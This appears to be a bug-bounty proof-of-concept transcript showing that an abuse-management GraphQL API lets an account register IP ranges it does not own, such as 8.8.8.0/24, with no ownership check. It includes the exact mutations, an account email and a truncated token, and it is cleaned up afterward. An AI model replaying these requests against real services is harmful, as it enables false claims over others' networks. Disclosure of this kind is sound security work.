@@ -1,0 +1,123 @@
+Abusix A-03 — Raw request/response transcript
+Date: 2026-11-26 (UTC timestamps as recorded)
+Account: dannyshine1028@outlook.com (accountId=189705, userId=192573, role=Owner)
+Endpoint: https://app.abusix.com/next-api/graphql
+Auth: Bearer <workOS access token from POST /next-api/auth/refresh-token>
+
+===================================================================
+STEP 1 — Schema discovery: CreateManualNetworkInput required fields
+===================================================================
+Request:
+  mutation($i:CreateManualNetworkInput!){createManualNetwork(input:$i)}
+  variables: {"i":{}}
+
+Response: HTTP 400
+  {"errors":[
+    {"message":"Variable \"$i\" got invalid value {}; Field \"netname\" of required type \"String!\" was not provided."},
+    {"message":"Variable \"$i\" got invalid value {}; Field \"cidr\" of required type \"String!\" was not provided."}
+  ]}
+
+Inference: CreateManualNetworkInput has exactly two required fields: netname (String!) and cidr (String!).
+No additional validation fields (LOA, ASN proof, ownership token, etc.) are present.
+
+===================================================================
+STEP 2 — Rejected field names (confirming minimal input shape)
+===================================================================
+{cidr:"8.8.8.0/24", name:"test"}:
+  -> "Field \"name\" is not defined by type \"CreateManualNetworkInput\""
+  -> "Field \"netname\" of required type \"String!\" was not provided."
+
+{network:"8.8.8.0/24"}:
+  -> "Field \"network\" is not defined by type \"CreateManualNetworkInput\""
+
+{ipRange:"8.8.8.0/24"}:
+  -> "Field \"ipRange\" is not defined by type \"CreateManualNetworkInput\""
+
+Conclusion: only {netname, cidr} are accepted by CreateManualNetworkInput.
+
+===================================================================
+STEP 3 — Register 8.8.8.0/24 (Google Public DNS)
+===================================================================
+Request:
+  POST /next-api/graphql
+  Authorization: Bearer eyJhbGciOiJSUzI1NiIsImtpZCI6InNzb19vaWRj...
+  {"query":"mutation($i:CreateManualNetworkInput!){createManualNetwork(input:$i)}",
+   "variables":{"i":{"netname":"bb-test-net","cidr":"8.8.8.0/24"}}}
+
+Response: HTTP 200
+  {"data":{"createManualNetwork":true}}
+
+KEY OBSERVATION:
+- The mutation accepted 8.8.8.0/24 (Google Public DNS, AS15169) without any ownership check.
+- No verification email, no DNS challenge, no WHOIS/RDAP cross-check, no LOA requirement.
+- The network is immediately persisted to the account.
+
+===================================================================
+STEP 4 — List networks (read-back)
+===================================================================
+Query: query{networks(limit:50){id cidr netname manualNetworkId}}
+
+Response: HTTP 200
+  {"data":{"networks":[
+    {"id":1244168,"netname":"bb-test-net","cidr":"8.8.8.0/24","manualNetworkId":26108}
+  ]}}
+
+KEY OBSERVATIONS:
+- The network is listed with two distinct IDs:
+  - id: 1244168 (general network record ID)
+  - manualNetworkId: 26108 (the ID required by removeManualNetwork mutation)
+- No verifiedAt or verificationSentAt fields exist on network objects (querying them
+  returns GRAPHQL_VALIDATION_FAILED), confirming there is NO verification flow.
+
+===================================================================
+STEP 5 — Failed cleanup attempt (wrong ID field)
+===================================================================
+Request:
+  mutation($i:Int!){removeManualNetwork(manualNetworkId:$i)}
+  variables: {"i": 1244168}   <-- used the network "id", not "manualNetworkId"
+
+Response: HTTP 200
+  {"errors":[{"message":"No manual network found with filter {\"id\":1244168}",
+              "extensions":{"code":"NOT_FOUND","errorName":"ManualNetworkNotFoundError"}}],
+   "data":null}
+
+Network still present after this attempt.
+
+===================================================================
+STEP 6 — Successful cleanup (correct manualNetworkId)
+===================================================================
+Request:
+  mutation($i:Int!){removeManualNetwork(manualNetworkId:$i)}
+  variables: {"i": 26108}   <-- correct manualNetworkId
+
+Response: HTTP 200
+  {"data":{"removeManualNetwork":true}}
+
+===================================================================
+STEP 7 — Confirm empty network list
+===================================================================
+Query: query{networks(limit:50){id cidr netname manualNetworkId}}
+
+Response: HTTP 200
+  {"data":{"networks":[]}}
+
+No pending state remains on the researcher's account related to this test.
+
+===================================================================
+Negative results for context (same session)
+===================================================================
+- createAsn("15169"): rejected with "No valid asn number" — ASN registration DOES validate
+  ownership (unlike createManualNetwork). Not vulnerable.
+- createAsn("13335"): same rejection. Confirms ASN validation is consistent.
+
+This makes the absence of validation on createManualNetwork more notable: the ASN path
+validates ownership, but the network path does not.
+
+===================================================================
+Additional note: comparison with A-01
+===================================================================
+A-01 (createAbuseAddress) and A-03 (createManualNetwork) share the same root cause:
+the mutation trusts the user's claim of resource ownership without verification.
+However, A-03 has NO verification step at all (not even a deferred one), while A-01
+at least sends a verification email (the issue being that the email itself is the
+weaponized artifact). A-03's impact is data-layer rather than email-layer.
